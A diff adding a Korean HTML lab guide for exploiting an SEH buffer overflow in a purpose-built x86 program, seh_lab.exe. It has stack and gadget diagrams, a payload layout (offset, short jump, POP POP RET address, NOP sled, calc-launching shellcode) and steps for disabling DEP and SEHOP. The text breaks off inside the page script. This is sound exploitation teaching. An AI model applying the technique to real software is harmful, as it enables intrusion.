@@ -1,0 +1,1017 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SEH 오버플로우 실습 설명서</title>
+<style>
+:root{
+  --paper:#f3f1ea; --grid:#d9dde6; --ink:#16284a; --ink2:#4a5a78; --line:#2a4274;
+  --panel:#fbfaf6; --ok:#1d6b45; --okbg:#e3f1e8; --ng:#a8401c; --ngbg:#f8e9df;
+  --hl:#fff3b8; --cmd:#101a2e; --cmdink:#e6edf7; --done:#c9d6ea;
+  --mono:Consolas,"D2Coding","Cascadia Mono",monospace;
+  --sans:"Malgun Gothic","Apple SD Gothic Neo","Noto Sans KR",sans-serif;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;font-family:var(--sans);color:var(--ink);font-size:15px;line-height:1.6;
+  background-color:var(--paper);
+  background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px);
+  background-size:24px 24px;}
+.sheet{max-width:1500px;margin:0 auto;padding:24px 20px 80px}
+code,kbd,.mono{font-family:var(--mono)}
+kbd{display:inline-block;border:1.5px solid var(--line);border-bottom-width:3px;border-radius:5px;background:#fff;
+  padding:0 7px;font-size:13px;font-weight:700;line-height:1.5;white-space:nowrap}
+code{background:#e8ebf2;border-radius:3px;padding:1px 5px;font-size:13.5px}
+a{color:var(--line)}
+h2{font-size:21px;margin:0}
+h3{font-size:16px;margin:0 0 8px}
+.small{font-size:13px;color:var(--ink2)}
+
+/* 표제란 */
+.titleblock{display:grid;grid-template-columns:1fr auto;border:2.5px solid var(--ink);background:var(--panel)}
+.titleblock .name{padding:16px 20px;border-right:2.5px solid var(--ink)}
+.titleblock h1{margin:0 0 4px;font-size:27px;letter-spacing:-.5px}
+.titleblock table{border-collapse:collapse;font-size:12.5px;height:100%}
+.titleblock td{border-bottom:1px solid var(--ink);padding:4px 12px;white-space:nowrap}
+.titleblock tr:last-child td{border-bottom:0}
+.titleblock td:first-child{border-right:1px solid var(--ink);color:var(--ink2)}
+
+.panel{background:var(--panel);border:2px solid var(--ink);margin-top:22px}
+.panel>header{display:flex;align-items:center;gap:12px;flex-wrap:wrap;border-bottom:2px solid var(--ink);padding:10px 16px;background:#e9edf5}
+.panel>.body{padding:16px}
+.tag{font-family:var(--mono);font-size:12px;font-weight:700;border:1.5px solid var(--ink);padding:1px 8px;background:#fff;white-space:nowrap}
+
+/* 전체 공정도 */
+.master{display:flex;flex-wrap:wrap;align-items:stretch;gap:0;row-gap:14px}
+.master a{flex:1 1 92px;min-width:92px;text-decoration:none;color:var(--ink);border:2px solid var(--ink);background:#fff;
+  padding:8px 6px 6px;text-align:center;position:relative;margin-right:22px;font-size:13px;line-height:1.35}
+.master a b{display:block;font-family:var(--mono);font-size:12px;color:var(--ink2)}
+.master a .cnt{display:block;font-family:var(--mono);font-size:11.5px;margin-top:4px;color:var(--ink2)}
+.master a::after{content:"";position:absolute;right:-22px;top:50%;width:20px;height:2px;background:var(--ink)}
+.master a::before{content:"";position:absolute;right:-23px;top:50%;margin-top:-5px;border:6px solid transparent;border-left-color:var(--ink);border-right:0;z-index:1}
+.master a:last-child{margin-right:0}
+.master a:last-child::after,.master a:last-child::before{display:none}
+.master a.term{border-radius:30px;flex:0 0 78px;min-width:78px;display:flex;align-items:center;justify-content:center;font-weight:700}
+.master a.done{background:var(--done)}
+.master a.done .cnt{color:var(--ok);font-weight:700}
+.master a:hover{background:var(--hl)}
+
+/* 배치: 본문 + 오른쪽 고정 기록표 */
+.layout{display:grid;grid-template-columns:minmax(0,1fr) 250px;gap:20px;align-items:start}
+.maincol{min-width:0}
+.side{position:sticky;top:12px;max-height:calc(100vh - 24px);overflow:auto;background:var(--panel);border:2px solid var(--ink)}
+.sidehd{display:flex;align-items:center;gap:8px;padding:8px 10px;border-bottom:2px solid var(--ink);background:#e9edf5}
+.side .rec{grid-template-columns:1fr;gap:8px;padding:10px}
+.side .rec input{font-size:16px;padding:4px 7px}
+.side .rec label.need{outline:3px solid var(--ng)}
+.sidenote{padding:0 10px 10px;font-size:12px}
+/* 기록표 */
+.rec{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:12px}
+.rec label{display:block;border:1.5px solid var(--ink);background:#fff;padding:8px 10px;font-size:12.5px}
+.rec label b{display:block;font-size:13.5px}
+.rec input{width:100%;margin-top:6px;font-family:var(--mono);font-size:17px;font-weight:700;padding:5px 8px;border:1.5px solid var(--line);
+  background:var(--hl);color:var(--ink);text-transform:uppercase}
+.rec input::placeholder{color:#b9b08a;font-weight:400}
+.rec .from{color:var(--ink2);font-family:var(--mono);font-size:11.5px}
+.rec .calc{font-family:var(--mono);font-size:12px;color:var(--ok);min-height:18px;margin-top:3px}
+
+/* 범례 */
+.legend{display:flex;flex-wrap:wrap;gap:8px 18px;font-size:13px;align-items:center}
+.legend span{display:inline-flex;align-items:center;gap:6px}
+.where{font-family:var(--mono);font-size:11.5px;font-weight:700;padding:1px 8px;border-radius:3px;color:#fff;white-space:nowrap}
+.w-cmd{background:#20304f}.w-dbg{background:#7a2e62}.w-win{background:#2c6a78}.w-you{background:#6b5a1e}
+
+/* 절차 흐름도 */
+.flow{display:grid;grid-template-columns:minmax(0,1fr) 34px minmax(0,340px);column-gap:0}
+.step{grid-column:1;border:2px solid var(--ink);background:#fff;position:relative}
+.step.done{background:#eef2f8}
+.step .hd{display:flex;align-items:center;gap:10px;padding:7px 12px;border-bottom:1.5px solid var(--ink);background:#f1f3f8}
+.step.done .hd{background:var(--done)}
+.step .no{font-family:var(--mono);font-weight:700;font-size:15px}
+.step .ttl{font-weight:700;flex:1}
+.step .chk{display:flex;align-items:center;gap:6px;font-size:12.5px;cursor:pointer;user-select:none;white-space:nowrap}
+.step .chk input{width:18px;height:18px;accent-color:var(--ok);cursor:pointer}
+.step .bd{padding:10px 12px 12px}
+.step .do{margin:0 0 4px}
+.step ol{margin:4px 0 4px;padding-left:22px}
+.cmd{display:flex;align-items:stretch;margin:8px 0;border:1.5px solid var(--cmd)}
+.cmd pre{flex:1;margin:0;background:var(--cmd);color:var(--cmdink);font-family:var(--mono);font-size:14.5px;padding:8px 12px;white-space:pre-wrap;word-break:break-all}
+.cmd pre::before{content:"> ";color:#7f93b8}
+.cmd button{border:0;border-left:1.5px solid var(--cmd);background:#dfe5f0;color:var(--ink);font-family:var(--sans);font-size:12.5px;font-weight:700;padding:0 12px;cursor:pointer;white-space:nowrap}
+.cmd button:hover{background:var(--hl)}
+.ph{background:#7a2e2e;color:#ffe9c9;padding:0 4px;border-radius:2px}
+.val{background:#35507f;color:#fff3b8;padding:0 3px;border-radius:2px}
+.see{margin-top:8px;border-left:5px solid var(--ok);background:var(--okbg);padding:7px 10px}
+.see b.l{color:var(--ok);font-size:12.5px;display:block}
+.see pre,.out{margin:5px 0 0;font-family:var(--mono);font-size:13px;white-space:pre-wrap;background:#fff;border:1px solid #b9d3c3;padding:6px 8px;color:#12301f}
+details.src{margin:8px 0;border:1.5px solid #8793ad;background:#f6f7fb}
+details.src>summary{cursor:pointer;padding:5px 10px;font-size:13px;font-weight:700;list-style:none;display:flex;align-items:center;gap:8px;user-select:none}
+details.src>summary::-webkit-details-marker{display:none}
+details.src>summary::before{content:"+";font-family:var(--mono);font-size:14px;width:18px;height:18px;line-height:16px;text-align:center;border:1.5px solid var(--ink);background:#fff;flex:none}
+details.src[open]>summary::before{content:"-"}
+details.src>summary:hover{background:var(--hl)}
+details.src>summary .fn{font-family:var(--mono);font-weight:400;color:var(--ink2);font-size:12.5px}
+details.src pre{margin:0;border-top:1.5px solid #8793ad;background:#1b2338;color:#dfe6f3;font-family:var(--mono);font-size:13px;line-height:1.5;padding:10px 12px;overflow-x:auto;white-space:pre;tab-size:4}
+details.src pre .cm{color:#8fb996}
+details.src .pts{margin:0;padding:2px 12px 8px 30px;font-size:13px}
+details.src .ptshd{padding:7px 12px 0;font-size:12px;font-weight:700;color:var(--ink2)}
+table.parts{border-collapse:collapse;width:100%;font-size:13px;background:#fff}
+table.parts th{background:#e9edf5;font-size:12px;text-align:left;padding:4px 10px;border-bottom:1.5px solid #8793ad}
+table.parts td{padding:4px 10px;border-bottom:1px solid #d5dae6;vertical-align:top}
+table.parts td:first-child{font-family:var(--mono);font-size:12.5px;width:42%;color:#0f2a5c;word-break:break-word}
+details.src .pts li{margin:2px 0}
+details.src .cut{padding:4px 12px;font-size:12px;color:var(--ink2);border-top:1px dashed #8793ad}
+.why{margin-top:8px;font-size:13px;color:var(--ink2);border-top:1px dashed #aab3c6;padding-top:6px}
+.why b{color:var(--ink)}
+
+.arrow{grid-column:1;height:26px;position:relative}
+.arrow::before{content:"";position:absolute;left:44px;top:0;bottom:6px;width:2px;background:var(--ink)}
+.arrow::after{content:"";position:absolute;left:38px;bottom:0;border:7px solid transparent;border-top-color:var(--ink);border-bottom:0}
+.arrow span{position:absolute;left:58px;top:3px;font-family:var(--mono);font-size:12px;font-weight:700;color:var(--ok)}
+
+.dec{grid-column:1;display:flex;align-items:center}
+.dec .dia{background:var(--ink);color:#fff;font-weight:700;font-size:13.5px;padding:9px 34px;min-width:92px;text-align:center;
+  clip-path:polygon(18px 0,calc(100% - 18px) 0,100% 50%,calc(100% - 18px) 100%,18px 100%,0 50%)}
+.dec .q{margin-left:10px;font-size:13.5px;font-weight:700}
+.decline{grid-column:2;align-self:center;height:2px;background:var(--ng);position:relative}
+.decline::after{content:"";position:absolute;right:-1px;top:-6px;border:7px solid transparent;border-left-color:var(--ng);border-right:0}
+.decline span{position:absolute;left:3px;top:-19px;font-family:var(--mono);font-size:11.5px;font-weight:700;color:var(--ng)}
+.fix{grid-column:3;align-self:center;border:2px dashed var(--ng);background:var(--ngbg);padding:8px 10px;font-size:13px}
+.fix b.l{color:var(--ng);display:block;font-size:12.5px}
+.fix ul{margin:3px 0 0;padding-left:18px}
+.endcap{grid-column:1;justify-self:start;margin-left:6px;border:2px solid var(--ok);color:var(--ok);background:var(--okbg);border-radius:30px;padding:5px 20px;font-weight:700}
+
+/* 도해 */
+.figs{display:grid;grid-template-columns:repeat(auto-fit,minmax(470px,1fr));gap:16px}
+.fig{border:1.5px solid var(--ink);background:#fff;padding:12px}
+.fig .cap{font-family:var(--mono);font-size:12px;font-weight:700;color:var(--ink2);margin-bottom:8px}
+.stack{border-collapse:collapse;width:100%;font-family:var(--mono);font-size:12.5px}
+.stack td{border:1.5px solid var(--ink);padding:5px 8px}
+.stack td.off{border:0;text-align:right;color:var(--ink2);white-space:nowrap;width:1%;padding-right:10px}
+.stack td.note{border:0;font-family:var(--sans);font-size:12.5px;color:var(--ink2);padding-left:10px}
+.c-buf{background:#e6ebf5}.c-n{background:#ffe2a8}.c-h{background:#ffc9b0}.c-s{background:#d5ecd9}.c-x{background:#f1f1f1;color:#666}
+.dbg{display:grid;grid-template-columns:3fr 2fr;grid-template-rows:auto 150px 90px auto;gap:0;border:2px solid var(--ink);font-size:12.5px}
+.dbg>div{border:1px solid var(--ink);padding:6px 8px;background:#fff}
+.dbg .tabs{grid-column:1/3;background:#e9edf5;font-family:var(--mono);font-size:12px}
+.dbg .tabs b{background:var(--hl);border:1.5px solid var(--ink);padding:0 6px}
+.dbg .status{grid-column:1/3;background:#e9edf5;font-family:var(--mono);font-size:12px}
+.dbg .n{display:inline-block;background:var(--ink);color:#fff;border-radius:50%;width:19px;height:19px;line-height:19px;text-align:center;font-size:11.5px;font-weight:700;margin-right:4px}
+.pipe{display:grid;grid-template-columns:minmax(0,1fr) 150px minmax(0,1fr) 190px minmax(0,1.25fr);align-items:stretch}
+.pipe .box{border:2px solid var(--ink);background:#fff;padding:10px 12px;font-size:13.5px}
+.pipe .box b.t{display:block;font-size:14.5px;margin-bottom:2px}
+.pipe .box .mono{font-size:12.5px;color:var(--ink2)}
+.pipe .via{position:relative;display:flex;flex-direction:column;justify-content:center;align-items:center;text-align:center;font-family:var(--mono);font-size:12px;font-weight:700;padding:4px 6px 26px;line-height:1.35}
+.pipe .via::before{content:"";position:absolute;left:0;right:8px;bottom:14px;height:2px;background:var(--ink)}
+.pipe .via::after{content:"";position:absolute;right:0;bottom:8px;border:7px solid transparent;border-left-color:var(--ink);border-right:0}
+.pipe .via small{font-family:var(--sans);font-weight:400;color:var(--ink2);font-size:11.5px}
+.users{display:grid;grid-template-columns:repeat(auto-fit,minmax(250px,1fr));gap:12px;margin-top:14px}
+.users div{border:1.5px solid var(--ink);background:#fff;padding:8px 12px;font-size:13.5px}
+.users b.t{display:block}
+table.map{border-collapse:collapse;width:100%;font-size:13px;margin-top:14px}
+table.map th,table.map td{border:1.5px solid var(--ink);padding:5px 9px;text-align:left;vertical-align:top}
+table.map th{background:#e9edf5;font-size:12.5px}
+table.map td.m{font-family:var(--mono);white-space:nowrap}
+@media (max-width:1140px){.pipe{grid-template-columns:1fr}.pipe .via{padding:6px 0 6px}.pipe .via::before,.pipe .via::after{display:none}.pipe .via b::after{content:" ↓"}}
+table.keys{border-collapse:collapse;width:100%;font-size:13.5px}
+table.keys td,table.keys th{border:1px solid #9aa6bd;padding:5px 9px;text-align:left;vertical-align:top}
+table.keys th{background:#e9edf5}
+.btn{border:1.5px solid var(--ink);background:#fff;color:var(--ink);font-family:var(--sans);font-size:12.5px;font-weight:700;padding:3px 12px;cursor:pointer}
+.btn:hover{background:var(--hl)}
+.bar{flex:1;min-width:120px;height:10px;border:1.5px solid var(--ink);background:#fff}
+.bar i{display:block;height:100%;background:var(--ok);width:0}
+.note{border-left:5px solid var(--line);background:#e9edf5;padding:8px 12px;margin-top:12px;font-size:13.5px}
+
+@media (max-width:1040px){
+  .layout{grid-template-columns:minmax(0,1fr)}
+  .side{order:-1;top:0;z-index:5;max-height:none;box-shadow:0 3px 8px rgba(22,40,74,.25)}
+  .sidehd,.sidenote,.side .from{display:none}
+  .side .rec{grid-template-columns:repeat(4,minmax(0,1fr));gap:6px;padding:6px}
+  .side .rec label{padding:4px 6px}
+  .side .rec label b{font-size:12px}
+  .side .rec input{font-size:13px;margin-top:2px}
+  .side .calc{font-size:10.5px;min-height:0}
+}
+@media (max-width:1140px){
+  .flow{grid-template-columns:minmax(0,1fr)}
+  .decline{display:none}
+  .fix{grid-column:1;margin:8px 0 0 26px}
+  .titleblock{grid-template-columns:1fr}
+  .titleblock .name{border-right:0;border-bottom:2.5px solid var(--ink)}
+}
+@media print{
+  body{background:#fff}
+  .cmd button,.btn,.chk{display:none!important}
+  .side{position:static;max-height:none}
+  .panel,.step,.dec,.fix{break-inside:avoid}
+}
+</style>
+</head>
+<body>
+<div class="sheet">
+<div class="layout">
+<div class="maincol">
+
+<div class="titleblock">
+  <div class="name">
+    <h1>SEH 기반 버퍼 오버플로우 실습 설명서</h1>
+    <div>위에서 아래로, 상자 하나씩. <b>할 일</b>을 하고 → <b>보여야 하는 것</b>과 비교하고 → 맞으면 체크하고 다음 상자로 간다.</div>
+  </div>
+  <table>
+    <tr><td>대상</td><td class="mono">seh_lab.exe (x86)</td></tr>
+    <tr><td>도구</td><td class="mono">x32dbg · Python 3 · lab.py</td></tr>
+    <tr><td>목표</td><td>예외가 날 때 내 코드(calc)가 실행된다</td></tr>
+    <tr><td>검증</td><td class="mono">2026-12-05 이 PC에서 전 공정 확인</td></tr>
+  </table>
+</div>
+
+<!-- 전체 공정도 -->
+<section class="panel">
+  <header><span class="tag">도면 A</span><h2>전체 공정도</h2>
+    <div class="bar"><i id="totalbar"></i></div><span class="mono small" id="totaltxt"></span>
+    <button class="btn" id="resetbtn">체크·기록 초기화</button></header>
+  <div class="body">
+    <div class="master" id="master"></div>
+    <div class="note"><b>막혔을 때의 정답지:</b> 어느 공정에서든 <code>python lab.py trace</code> 를 치면, 지금 payload.bin 으로 x32dbg 에서 보게 될 장면(예외 위치, SEH 체인, 스택 값)을 디버거 없이 순서대로 보여준다. 내 화면과 비교하면 어디서 달라졌는지 바로 찾을 수 있다.</div>
+  </div>
+</section>
+
+<!-- 원리 도해 -->
+<section class="panel" id="figs">
+  <header><span class="tag">도면 B</span><h2>원리 도해 (실습 중에 옆에 띄워두고 본다)</h2></header>
+  <div class="body">
+    <div class="figs">
+      <div class="fig">
+        <div class="cap">B-1. vuln() 스택과 payload.bin 이 덮는 위치</div>
+        <table class="stack">
+          <tr><td class="off">낮은 주소 · +0</td><td class="c-buf">char buf[256] ← fread 가 여기서부터 씀</td><td class="note">'A' 로 채움</td></tr>
+          <tr><td class="off">+256</td><td class="c-buf">다른 지역변수 16바이트</td><td class="note">'A' 로 채움</td></tr>
+          <tr><td class="off"><b>+272</b></td><td class="c-n"><b>nSEH</b> (다음 레코드 주소)</td><td class="note">→ <code>EB 06 90 90</code></td></tr>
+          <tr><td class="off"><b>+276</b></td><td class="c-h"><b>Handler</b> (예외 처리 함수 주소)</td><td class="note">→ PPR 주소</td></tr>
+          <tr><td class="off">+280</td><td class="c-s">scopetable · trylevel · saved EBP · RET …</td><td class="note">→ NOP 16개 + 셸코드</td></tr>
+          <tr><td class="off">높은 주소 · +516</td><td class="c-x">스택의 끝 (이 뒤는 쓸 수 없음)</td><td class="note">여기를 넘으면 fread 안에서 예외</td></tr>
+        </table>
+        <div class="small" style="margin-top:8px">색칠된 nSEH + Handler 8바이트가 <b>SEH 레코드</b>다. 버퍼보다 높은 주소에 있어서, 버퍼를 넘치게 쓰면 덮인다. +272 는 이 빌드의 값이고 공정 2에서 직접 구한다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-2. Handler 가 호출된 순간의 스택 → POP POP RET</div>
+        <table class="stack">
+          <tr><td class="off">[esp]</td><td class="c-x">ntdll 복귀주소</td><td class="note">① <code>pop</code> 으로 버림</td></tr>
+          <tr><td class="off">[esp+4]</td><td class="c-x">ExceptionRecord 포인터</td><td class="note">② <code>pop</code> 으로 버림</td></tr>
+          <tr><td class="off">[esp+8]</td><td class="c-n"><b>덮은 SEH 레코드의 주소</b></td><td class="note">③ <code>ret</code> → EIP 가 이 주소로</td></tr>
+        </table>
+        <div style="text-align:center;font-family:var(--mono);font-weight:700;margin:6px 0">↓ ret 이후 EIP</div>
+        <table class="stack">
+          <tr><td class="off">레코드+0</td><td class="c-n">EB 06 &nbsp;90 90 &nbsp;= jmp +6 / nop / nop</td><td class="note">④ 6바이트 건너뜀</td></tr>
+          <tr><td class="off">레코드+4</td><td class="c-h">PPR 주소 4바이트 (코드 아님)</td><td class="note">건너뛰는 부분</td></tr>
+          <tr><td class="off">레코드+8</td><td class="c-s">90 90 90 … 셸코드</td><td class="note">⑤ 여기 도착 → 실행</td></tr>
+        </table>
+        <div class="small" style="margin-top:8px">스택 주소를 몰라도 되는 이유: ntdll 이 레코드 주소를 [esp+8] 에 넣어주기 때문이다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-3. x32dbg 화면에서 볼 곳</div>
+        <div class="dbg">
+          <div class="tabs">탭: <b>CPU</b> · 로그 · 중단점 · 메모리 맵 · 호출 스택 · <b>SEH</b> · … &nbsp;<span class="n">5</span></div>
+          <div><span class="n">1</span><b>디스어셈블리</b><br>회색 막대가 있는 줄 = EIP(다음에 실행될 명령).<br>주소 | 바이트 | 명령 순서.</div>
+          <div><span class="n">2</span><b>레지스터</b><br>EIP, ESP 값을 본다.</div>
+          <div><span class="n">3</span><b>덤프</b></div>
+          <div><span class="n">4</span><b>스택</b><br>맨 윗줄 = [esp]<br>셋째 줄 = [esp+8]</div>
+          <div class="status"><span class="n">6</span>상태줄: 일시 중지됨 · <b>First chance exception on …</b> 같은 멈춘 이유</div>
+        </div>
+        <div class="small" style="margin-top:8px">SEH 탭의 각 줄이 레코드 하나다. <b>Address</b> = 레코드 주소(nSEH 가 있는 곳), <b>Handler</b> = 호출될 함수 주소. 다 본 뒤엔 CPU 탭으로 돌아온다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-4. 쓰는 키는 이것뿐</div>
+        <table class="keys">
+          <tr><th>키</th><th>하는 일</th></tr>
+          <tr><td><kbd>F9</kbd></td><td>실행. 다음에 멈출 곳(중단점·예외)까지 달린다</td></tr>
+          <tr><td><kbd>Shift</kbd>+<kbd>F9</kbd></td><td>실행하되 <b>예외를 프로그램에 넘긴다</b> → SEH 핸들러가 호출됨</td></tr>
+          <tr><td><kbd>F7</kbd></td><td>명령 한 줄만 실행 (안으로 들어감)</td></tr>
+          <tr><td><kbd>F2</kbd></td><td>선택한 줄에 중단점 켜기/끄기</td></tr>
+          <tr><td><kbd>Ctrl</kbd>+<kbd>G</kbd></td><td>주소나 이름으로 이동. 클릭해 둔 창(CPU/스택)에 적용된다</td></tr>
+          <tr><td><kbd>Ctrl</kbd>+<kbd>F2</kbd></td><td>프로그램 재시작 (payload.bin 을 새로 읽는다)</td></tr>
+        </table>
+        <div class="small" style="margin-top:8px"><b>“예외까지 실행”</b> = <kbd>F9</kbd> 를 상태줄에 <span class="mono">First chance exception</span> 이 나올 때까지 누른다(보통 2~3번. 시스템 중단점 → 진입점 → 예외).</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="panel" id="figc">
+  <header><span class="tag">도면 C</span><h2>payload.bin 이 프로그램 안에서 가는 길</h2></header>
+  <div class="body">
+    <div class="pipe">
+      <div class="box"><b class="t">① 디스크의 파일</b>main 폴더의 <code>payload.bin</code><br><span class="mono">lab.py 가 만든 바이트열</span></div>
+      <div class="via"><b>fopen(path, "rb")</b><small>이름만 있으므로<br>현재 폴더에서 찾는다</small></div>
+      <div class="box"><b class="t">② 열린 파일 f</b>아직 아무것도 안 읽음<br><span class="mono">"rb" = 바이트 그대로</span></div>
+      <div class="via"><b>fread(buf, 1, 2000, f)</b><small>최대 2000바이트를<br>buf 부터 차례로 복사</small></div>
+      <div class="box"><b class="t">③ vuln() 의 스택</b>파일의 <b>n</b>번째 바이트 → 주소 <b>buf + n</b><br><span class="mono">변환도, 길이 검사도 없다</span></div>
+    </div>
+
+    <div class="note" style="margin-top:14px">프로그램이 하는 일은 여기까지다. <code>buf</code> 의 내용을 해석하거나 화면에 찍는 코드는 없다. 그런데도 payload 가 “쓰이는” 이유는, buf 를 넘쳐 흐른 바이트가 <b>다른 것이 읽는 칸</b>에 들어가 있기 때문이다.</div>
+
+    <div class="users">
+      <div><b class="t">읽는 쪽 1 — fread</b>파일을 스택에 복사할 뿐이다. 256바이트 칸인지 모른다. 00 바이트도 그대로 복사한다.</div>
+      <div><b class="t">읽는 쪽 2 — Windows (ntdll)</b>예외가 나면 SEH 레코드의 <b>Handler 4바이트</b>를 함수 주소로 읽어서 호출한다. 그 4바이트가 파일의 +276 ~ +279 다.</div>
+      <div><b class="t">읽는 쪽 3 — CPU</b>POP POP RET 뒤에 EIP 가 레코드 주소로 오면, <b>nSEH 칸부터의 바이트</b>를 명령으로 실행한다. 파일의 +272 부터다.</div>
+    </div>
+
+    <table class="map">
+      <thead><tr><th>payload.bin 안의 위치</th><th>복사되는 메모리 주소</th><th>원래 그 자리에 있던 것</th><th>누가 읽나</th><th>최종 payload 에서 넣는 것</th></tr></thead>
+      <tbody id="mapbody"></tbody>
+    </table>
+    <div class="small" style="margin-top:6px" id="mapnote"></div>
+
+    <div class="note"><b>직접 확인하는 곳:</b> 소스는 공정 0-3 의 “소스 보기 · 실습 대상 프로그램”, 읽은 바이트 수는 콘솔의 <code>read N bytes</code>, 메모리에 들어온 모습은 공정 2-5 에서 x32dbg 덤프 창으로 본다.</div>
+  </div>
+</section>
+
+<section class="panel">
+  <header><span class="tag">범례</span>
+    <div class="legend">
+      <span><span class="where w-you">탐색기</span></span>
+      <span><span class="where w-cmd">CMD</span> 명령 프롬프트 (main 폴더)</span>
+      <span><span class="where w-dbg">x32dbg</span></span>
+      <span><span class="where w-win">Windows</span> 설정</span>
+      <span>▮ <b style="color:var(--ok)">초록</b> = 보여야 하는 것</span>
+      <span>▯ <b style="color:var(--ng)">점선</b> = 안 맞을 때 조치</span>
+      <span><b>[+] 소스 보기</b> = 그 명령이 실제로 하는 일</span>
+    </div>
+    <button class="btn" id="srcall" style="margin-left:auto">소스 모두 펼치기</button>
+  </header>
+</section>
+
+<div id="stages"></div>
+
+<section class="panel">
+  <header><span class="tag">부록</span><h2>파일과 명령 한눈에</h2></header>
+  <div class="body">
+    <table class="keys">
+      <tr><th>명령</th><th>만드는 payload.bin / 하는 일</th><th>공정</th></tr>
+      <tr><td class="mono">python lab.py check</td><td>빌드 점검(x86·ASLR·DEP·SafeSEH) + 가젯·WinExec 주소 정답</td><td>0, 3</td></tr>
+      <tr><td class="mono">python lab.py hello</td><td>6바이트. 정상 동작 확인용</td><td>0</td></tr>
+      <tr><td class="mono">python lab.py crash</td><td>'A' × 400</td><td>0, 1</td></tr>
+      <tr><td class="mono">python lab.py pattern</td><td>겹치지 않는 패턴 400바이트</td><td>2</td></tr>
+      <tr><td class="mono">python lab.py offset 값</td><td>Handler 값 → 오프셋 계산·저장</td><td>2</td></tr>
+      <tr><td class="mono">python lab.py bbcc</td><td>A×OFFSET + BBBB + CCCC</td><td>2</td></tr>
+      <tr><td class="mono">python lab.py set ppr|iat 주소</td><td>주소 저장 + 맞는 주소인지 검사</td><td>3</td></tr>
+      <tr><td class="mono">python lab.py boom</td><td>A×OFFSET + CC CC CC CC + PPR</td><td>4</td></tr>
+      <tr><td class="mono">python lab.py exploit</td><td>A×OFFSET + EB 06 90 90 + PPR + NOP×16 + 셸코드</td><td>5</td></tr>
+      <tr><td class="mono">python lab.py trace</td><td>정답지: 예외 흐름 자동 추적</td><td>전체</td></tr>
+      <tr><td class="mono">python lab.py show / reset</td><td>저장된 값 보기 / 지우기</td><td>-</td></tr>
+    </table>
+  </div>
+</section>
+
+</div>
+<aside class="side" id="record">
+  <div class="sidehd"><span class="tag">기록표</span><b>내가 찾은 값</b></div>
+  <div class="rec">
+    <label><b>① Handler 값</b><span class="from">공정 2-3 · SEH 탭 Handler 칸</span>
+      <input id="v_handler" maxlength="8" placeholder="예: 41326A41"><div class="calc" id="c_handler"></div></label>
+    <label><b>② 레코드 주소</b><span class="from">공정 2-3 · SEH 탭 Address 칸</span>
+      <input id="v_rec" maxlength="8" placeholder="예: 001AFF0C"><div class="calc" id="c_rec"></div></label>
+    <label><b>③ PPR 주소</b><span class="from">공정 3-1 · pop/pop/ret 첫 줄</span>
+      <input id="v_ppr" maxlength="8" placeholder="예: 00407420"><div class="calc"></div></label>
+    <label><b>④ WinExec IAT 주소</b><span class="from">공정 3-3 · FF 15 뒤 4바이트</span>
+      <input id="v_iat" maxlength="8" placeholder="예: 0048C000"><div class="calc"></div></label>
+  </div>
+  <div class="small sidenote">적으면 명령어에 자동으로 들어간다. 예시는 폴더의 seh_lab.exe 에서 확인된 값이다. 다시 빌드하면 ③④, 재부팅하면 ②가 달라질 수 있으니 직접 읽어서 적는다.</div>
+</aside>
+</div>
+</div>
+
+<script>
+// ---------- 공정 데이터 ----------
+// 문자열 안의 {{handler}} {{rec}} {{ppr}} {{iat}} 는 기록표 값으로 바뀐다.
+const STAGES = [
+{ id:"s0", no:"0", name:"준비·점검", goal:"도구가 다 있고, 보호기법이 꺼져 있는지 확인한다. 처음 한 번만 하면 된다.", steps:[
+  { w:"you", t:"main 폴더에서 명령 프롬프트 열기",
+    d:"탐색기로 <code>main</code> 폴더를 연다 → 위쪽 <b>주소창</b>을 클릭 → <code>cmd</code> 입력 → <kbd>Enter</kbd>. 이 창을 실습 내내 켜 둔다.",
+    see:"검은 창이 뜨고, 맨 아랫줄이 <code>…\\SEHException\\main&gt;</code> 로 끝난다.",
+    q:"main&gt; 으로 끝나나?", no:["다른 폴더면 <code>cd</code> 로 옮기지 말고, 창을 닫고 main 폴더 주소창에서 다시 연다."] },
+  { w:"cmd", t:"빌드 상태 점검", c:"python lab.py check", src:["check"],
+    see:"다섯 줄이 모두 <code>[OK]</code> 이고 마지막에 <code>[+] 빌드 정상. 다음 단계로.</code>",
+    out:"  [OK] 32비트(x86)        machine=014C\n  [OK] Image base        00400000\n  [OK] ASLR 꺼짐          DYNAMICBASE=0\n  [OK] DEP 꺼짐           NXCOMPAT=0\n  [OK] SafeSEH 꺼짐       handler count=0",
+    q:"전부 [OK] 인가?", no:["<code>python</code> 을 못 찾으면 Python 3 설치 후 창을 다시 연다.","[NG] 가 있으면 <code>build.bat</code> 을 더블클릭해 다시 빌드한다. (64비트로 나오면 <b>x86 Native Tools Command Prompt</b> 에서 build.bat 실행)"],
+    why:"SEH 공격은 32비트에서만 된다. ASLR 이 꺼져 있어야 exe 주소(004xxxxx)가 매번 같다." },
+  { w:"cmd", t:"프로그램이 정상일 때 모습 보기", c:"python lab.py hello\nseh_lab.exe", src:["hello","write","c"],
+    see:"예외가 나도 프로그램이 스스로 처리하고 끝난다.", out:"read 6 bytes\nexception handled normally",
+    q:"두 줄이 나왔나?", no:["<code>cannot open payload.bin</code> → 프롬프트가 main 폴더가 아니다. 0-1 부터."],
+    why:"이 메시지를 찍는 것이 vuln() 의 <b>원래 SEH 핸들러</b>다. 우리는 이 핸들러 주소를 덮어서 다른 곳이 불리게 만든다." },
+  { w:"win", t:"이 프로그램만 SEHOP·DEP 끄기",
+    d:"<ol><li>시작 → <b>Windows 보안</b> → 앱 및 브라우저 컨트롤 → <b>Exploit Protection 설정</b></li><li><b>프로그램 설정</b> 탭 → 사용자 지정할 프로그램 추가 → <b>이름으로 추가</b> → <code>seh_lab.exe</code></li><li><b>DEP(데이터 실행 방지)</b>: “시스템 설정 재정의” 체크 → <b>끔</b></li><li><b>SEHOP(예외 체인 유효성 검사)</b>: “시스템 설정 재정의” 체크 → <b>끔</b></li><li>적용. <b>시스템 설정</b> 탭은 건드리지 않는다.</li></ol>",
